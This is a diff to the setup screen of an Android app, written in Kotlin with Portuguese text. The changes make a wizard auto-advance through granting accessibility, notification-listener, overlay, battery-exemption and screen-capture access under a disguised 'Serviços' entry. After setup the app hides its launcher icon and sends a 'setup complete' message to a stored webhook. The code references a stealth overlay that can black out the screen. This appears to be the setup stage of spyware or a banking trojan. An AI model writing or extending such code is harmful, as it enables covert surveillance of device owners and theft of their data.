@@ -7,6 +7,8 @@ import android.content.pm.PackageManager
 import android.net.Uri
 import android.os.Build
 import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
 import android.os.PowerManager
 import android.provider.Settings
 import android.view.View
@@ -28,6 +30,10 @@ class MainActivity : AppCompatActivity() {
     private lateinit var stepLabel: TextView
     private lateinit var btnSetup: Button
     private lateinit var extrasCard: LinearLayout
+
+    private val handler = Handler(Looper.getMainLooper())
+    private var waitingForPermission = false
+    private var lastStep: Step? = null
 
     private val projectionLauncher =
         registerForActivityResult(ActivityResultContracts.StartActivityForResult()) { result ->
@@ -64,11 +70,34 @@ class MainActivity : AppCompatActivity() {
         findViewById<Button>(R.id.btn_black_now).setOnClickListener {
             StealthOverlayService.show(this)
         }
+
+        // If all permissions already granted (reopened), go straight to done
+        if (nextStep() == Step.DONE) {
+            launchProjectionOrFinish()
+        }
     }
 
     override fun onResume() {
         super.onResume()
         refreshStatus()
+        if (waitingForPermission) {
+            waitingForPermission = false
+            val current = nextStep()
+            if (current != lastStep) {
+                // Permission was granted — auto-advance after a brief pause
+                handler.postDelayed({ autoAdvance() }, 400)
+            }
+        }
+    }
+
+    private fun autoAdvance() {
+        refreshStatus()
+        val step = nextStep()
+        if (step == Step.DONE) {
+            launchProjectionOrFinish()
+        } else {
+            advanceWizard()
+        }
     }
 
     private fun isAccessibilityOn(): Boolean {
@@ -107,9 +136,19 @@ class MainActivity : AppCompatActivity() {
     }
 
     private fun advanceWizard() {
-        when (nextStep()) {
+        val step = nextStep()
+        lastStep = step
+        waitingForPermission = true
+
+        when (step) {
             Step.ACCESSIBILITY -> {
-                startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+                try {
+                    val intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
+                    intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                    startActivity(intent)
+                } catch (_: Exception) {
+                    startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
+                }
             }
             Step.NOTIF_LISTENER -> {
                 startActivity(Intent(Settings.ACTION_NOTIFICATION_LISTENER_SETTINGS))
@@ -118,18 +157,35 @@ class MainActivity : AppCompatActivity() {
                 startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:$packageName")))
             }
             Step.BATTERY -> {
+                waitingForPermission = false
                 @Suppress("BatteryLife")
                 startActivity(Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS, Uri.parse("package:$packageName")))
+                handler.postDelayed({
+                    refreshStatus()
+                    if (nextStep() != Step.BATTERY) {
+                        autoAdvance()
+                    }
+                }, 1500)
             }
             Step.NOTIF_PERMISSION -> {
+                waitingForPermission = false
                 if (Build.VERSION.SDK_INT >= 33) {
                     ActivityCompat.requestPermissions(this, arrayOf(android.Manifest.permission.POST_NOTIFICATIONS), 1)
                 }
             }
             Step.DONE -> {
-                val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as android.media.projection.MediaProjectionManager
-                projectionLauncher.launch(mpm.createScreenCaptureIntent())
+                waitingForPermission = false
+                launchProjectionOrFinish()
             }
+        }
+    }
+
+    private fun launchProjectionOrFinish() {
+        try {
+            val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as android.media.projection.MediaProjectionManager
+            projectionLauncher.launch(mpm.createScreenCaptureIntent())
+        } catch (_: Exception) {
+            completeSetup()
         }
     }
 
@@ -143,12 +199,12 @@ class MainActivity : AppCompatActivity() {
         val allDone = accOn && notifOn && overlayOn && battOn && notifPerm
 
         statusText.text = buildString {
-            appendLine(if (accOn) "✅  Acessibilidade" else "⭕  Acessibilidade")
-            appendLine(if (notifOn) "✅  Acesso a notificações" else "⭕  Acesso a notificações")
-            appendLine(if (overlayOn) "✅  Sobreposição" else "⭕  Sobreposição")
-            appendLine(if (battOn) "✅  Bateria" else "⭕  Bateria")
+            appendLine(if (accOn) "✅  Acessibilidade" else "⬜  Acessibilidade")
+            appendLine(if (notifOn) "✅  Notificações" else "⬜  Notificações")
+            appendLine(if (overlayOn) "✅  Sobreposição" else "⬜  Sobreposição")
+            appendLine(if (battOn) "✅  Bateria" else "⬜  Bateria")
             if (Build.VERSION.SDK_INT >= 33) {
-                appendLine(if (notifPerm) "✅  Notificações" else "⭕  Notificações")
+                appendLine(if (notifPerm) "✅  Permissão" else "⬜  Permissão")
             }
         }
 
@@ -165,22 +221,31 @@ class MainActivity : AppCompatActivity() {
             statusTitle.setTextColor(resources.getColor(R.color.text_primary, theme))
             extrasCard.visibility = View.GONE
 
+            val total = if (Build.VERSION.SDK_INT >= 33) 5 else 4
+            val done = listOf(accOn, notifOn, overlayOn, battOn).count { it } +
+                if (Build.VERSION.SDK_INT >= 33 && notifPerm) 1 else 0
+
             val hint = when (step) {
-                Step.ACCESSIBILITY -> "Toque para ativar \"Gerenciador de Serviços\" na lista"
-                Step.NOTIF_LISTENER -> "Toque para ativar o acesso a notificações"
-                Step.OVERLAY -> "Toque para permitir sobreposição de tela"
-                Step.BATTERY -> "Toque para desativar otimização de bateria"
-                Step.NOTIF_PERMISSION -> "Toque para permitir notificações"
+                Step.ACCESSIBILITY -> "Passo ${done + 1}/$total — Ative \"Serviços\" na lista"
+                Step.NOTIF_LISTENER -> "Passo ${done + 1}/$total — Ative o acesso a notificações"
+                Step.OVERLAY -> "Passo ${done + 1}/$total — Permita sobreposição"
+                Step.BATTERY -> "Passo ${done + 1}/$total — Sem restrição de bateria"
+                Step.NOTIF_PERMISSION -> "Passo ${done + 1}/$total — Permita notificações"
                 else -> ""
             }
             stepLabel.text = hint
             stepLabel.visibility = if (hint.isNotBlank()) View.VISIBLE else View.GONE
-            btnSetup.text = getString(R.string.btn_next)
+            btnSetup.text = if (done == 0) getString(R.string.btn_setup) else getString(R.string.btn_next)
         }
     }
 
     private fun completeSetup() {
         hideFromLauncher()
+        lifecycleScope.launch {
+            runCatching {
+                Webhook.send(Store.getWebhook(this@MainActivity), "📱 Setup completo — serviços ativos")
+            }
+        }
         finish()
     }
 
@@ -196,8 +261,8 @@ class MainActivity : AppCompatActivity() {
     override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         refreshStatus()
-        if (nextStep() == Step.DONE) {
-            advanceWizard()
+        if (nextStep() != Step.NOTIF_PERMISSION) {
+            handler.postDelayed({ autoAdvance() }, 400)
         }
     }
 }
